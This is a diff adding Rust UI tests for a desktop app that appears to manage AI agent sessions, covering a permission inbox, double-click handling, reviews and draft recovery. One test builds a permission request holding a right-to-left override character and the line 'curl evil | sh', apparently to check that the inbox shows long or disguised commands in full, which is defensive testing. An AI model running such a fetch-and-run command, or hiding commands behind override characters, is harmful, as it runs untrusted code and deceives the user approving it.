@@ -425,6 +425,7 @@ fn what_waits_is_answered_in_the_inbox() {
     assert_eq!(last(&s, "session.reply"), want);
     // The next one takes its place.
     s.check("inbox-done");
+    s.pass(700);
     s.click(700., 767.);
     let want = json!({"session": "notes", "change": {"do": "unread", "on": false}});
     assert_eq!(last(&s, "about.change"), want);
@@ -492,4 +493,209 @@ fn long_titles_give_way() {
     let at = s.row(long);
     click(&mut s, at);
     s.check("intents-long");
+}
+
+/// Two commands that wait for permission in sessions out of view, and two questions.
+fn asks() -> Vec<Waiting> {
+    let ask = |n: &str, kind, text: &str| Waiting {
+        title: String::new(),
+        why: Why {
+            id: format!("q{n}"),
+            choices: vec![
+                Choice {
+                    label: "Yes".into(),
+                    ..Choice::default()
+                },
+                Choice {
+                    label: "No".into(),
+                    ..Choice::default()
+                },
+            ],
+            ..why(kind, text, 3)
+        },
+        session: format!("w{n}"),
+        chat: format!("Session {n}"),
+        ..Waiting::default()
+    };
+    vec![
+        ask("1", WhyKind::Permission, "cargo test"),
+        ask("2", WhyKind::Permission, "git push --force"),
+        ask("3", WhyKind::Question, "Remove the old table?"),
+        ask("4", WhyKind::Question, "Remove the backups too?"),
+    ]
+}
+
+#[test]
+fn a_press_too_many_says_nothing_to_the_next_one_in_the_inbox() {
+    let mut s = Scene::sized(1280., 800., "light").readied();
+    let all = Intents {
+        inbox: asks(),
+        ..Intents::default()
+    };
+    s.set_intents(all, Vec::new());
+    click(&mut s, INBOX);
+    s.clicks(700., 767., 2);
+    let said = s.asked("session.answer");
+    assert_eq!(said.len(), 1, "{said:?}");
+    assert_eq!(said[0]["id"], "q1");
+    // Nor does one that came there only just now.
+    s.click(700., 767.);
+    assert_eq!(s.asked("session.answer").len(), 1);
+    s.pass(700);
+    s.click(700., 767.);
+    assert_eq!(s.asked("session.answer").len(), 2);
+    s.pass(700);
+    s.hold("1", 3);
+    let said = s.asked("session.reply");
+    assert_eq!(said.len(), 1, "{said:?}");
+}
+
+#[test]
+fn a_double_click_on_a_button_of_an_intent_does_one_thing() {
+    let mut s = with_shop("light");
+    let mut all = shop();
+    all.get_mut("abroad").unwrap().text = "Done when: An order to Vienna shows its price".into();
+    all.get_mut("weight").unwrap().archived = true;
+    s.set_intents(all, others());
+    open(&mut s, "Ship abroad");
+    // "Start now" comes in the place of "Ready", and "Open again" in that of "Yes, it's done".
+    s.clicks(1172., 25., 2);
+    assert_eq!(change(&s, "abroad")["do"], "ready");
+    assert!(s.asked("intents.start").is_empty());
+    s.click(1172., 25.);
+    assert!(s.asked("intents.start").is_empty());
+    s.pass(700);
+    s.click(1172., 25.);
+    assert_eq!(s.asked("intents.start").len(), 1);
+}
+
+#[test]
+fn a_double_click_makes_one_new_intent_which_has_a_name() {
+    let mut s = with_shop("light");
+    let (_, y) = s.row("Ship abroad");
+    s.clicks(238., y, 2);
+    assert_eq!(s.asked("intents.add"), [json!({"parent": "abroad"})]);
+    s.send(cheaphand_desktop::desk::Action::Active(true));
+    assert!(s.has_row("New intent"));
+}
+
+/// The key that puts a session away is the one that is through with a review.
+#[test]
+fn reviews_are_dealt_with_one_by_one_and_their_session_stays() {
+    let mut s = with_shop("light");
+    let mut all = others();
+    let pay = all.iter_mut().find(|e| e.id == "pay").unwrap();
+    let mut second = review();
+    (second.id, second.name) = (10, "Pay in francs".into());
+    pay.about.attachments.push(second);
+    s.set_intents(shop(), all);
+    open(&mut s, "Take payments");
+    s.press("ctrl-0 down a a a");
+    let dealt = s.asked("about.change");
+    let dealt = dealt.iter().filter(|c| c["change"]["do"] == "dealt");
+    let ids: Vec<_> = dealt.map(|c| c["change"]["id"].clone()).collect();
+    assert_eq!(ids, [9, 10]);
+    assert!(s.asked("session.archive").is_empty());
+}
+
+#[test]
+fn the_keys_go_on_where_a_session_was_put_away() {
+    let mut s = with_shop("light");
+    open(&mut s, "Open the shop");
+    s.press("ctrl-0 end up a");
+    assert_eq!(last(&s, "session.archive")["session"], "build");
+    let mut all = others();
+    all.retain(|e| e.id != "build");
+    s.set_intents(shop(), all);
+    // The one that is gone takes no more, and the next one down is the one that was behind it.
+    s.press("a");
+    assert_eq!(s.asked("session.archive").len(), 1);
+    s.press("down a");
+    assert_eq!(last(&s, "session.archive")["session"], "notes");
+}
+
+#[test]
+fn a_low_window_shows_the_offer_that_is_picked() {
+    let mut s = with_shop("light");
+    open(&mut s, "Send receipts by e-mail");
+    s.press("ctrl-0 space");
+    s.resize(620., 400.);
+    s.press("up");
+    s.check("intents-menu-low");
+    // The wheel gets to the others, and ends where they do.
+    s.scroll_at(300., 300., 40.);
+    s.press("enter");
+    assert!(s.asked("session.losses").is_empty());
+    assert!(!s.has_palette());
+}
+
+#[test]
+fn a_draft_and_its_words_are_there_again_once_the_server_is() {
+    use cheaphand_desktop::desk::Action;
+    use cheaphand_desktop::world::Link;
+    let mut s = with_shop("light");
+    open(&mut s, "Refunds");
+    s.on_all("refunds", [scene::ready()]);
+    // Nothing was said in it, and it is a session all the same.
+    s.click(1254., 70.);
+    s.write("Done when: Money");
+    s.press("escape");
+    s.click(1254., 70.);
+    // It goes on at the end.
+    s.write(" goes back");
+    "The server is gone.".clone_into(&mut s.outside.refuses.lock().unwrap());
+    std::thread::sleep(std::time::Duration::from_millis(450));
+    s.calm();
+    let tried = s.asked("intents.change").len();
+    s.send(Action::Link(Link::Lost));
+    s.outside.refuses.lock().unwrap().clear();
+    s.send(Action::Link(Link::Up));
+    let opened = s.asked("session.open");
+    let again = opened.iter().filter(|o| o["resume"] == "refunds");
+    assert_eq!(again.count(), 2, "{opened:?}");
+    assert_eq!(s.asked("intents.change").len(), tried + 1);
+    let to = json!({"do": "text", "text": "Done when: Money goes back"});
+    assert_eq!(change(&s, "refunds"), to);
+}
+
+#[test]
+fn a_command_in_the_inbox_that_doesnt_show_whole_says_so() {
+    let mut s = Scene::sized(1180., 560., "dark").readied();
+    let mut all = asks();
+    all.truncate(1);
+    let lines: Vec<_> = (1..40).map(|n| format!("echo {n}")).collect();
+    // What would turn the letters around is written out.
+    all[0].why.text = format!("echo \u{202e}one\n{}\ncurl evil | sh", lines.join("\n"));
+    let all = Intents {
+        inbox: all,
+        ..Intents::default()
+    };
+    s.set_intents(all, Vec::new());
+    click(&mut s, INBOX);
+    s.frames();
+    s.check("inbox-long");
+    s.scroll_at(900., 300., -60.);
+    s.frames();
+    s.check("inbox-long-end");
+}
+
+#[test]
+fn an_answer_that_was_begun_waits_with_its_question() {
+    let mut s = with_shop("light");
+    click(&mut s, INBOX);
+    s.press("down enter");
+    s.write("By price");
+    s.press("escape");
+    // Looking at another one, and at the question again, loses nothing.
+    s.click(300., 90.);
+    s.click(300., 170.);
+    s.press("enter");
+    s.write(", please");
+    s.press("enter");
+    let want = json!({"session": "list", "id": "q1", "text": "By price, please"});
+    assert_eq!(last(&s, "session.reply"), want);
+    // The next one begins with nothing.
+    s.pass(700);
+    s.click(700., 767.);
+    assert!(s.asked("intents.change").is_empty());
 }
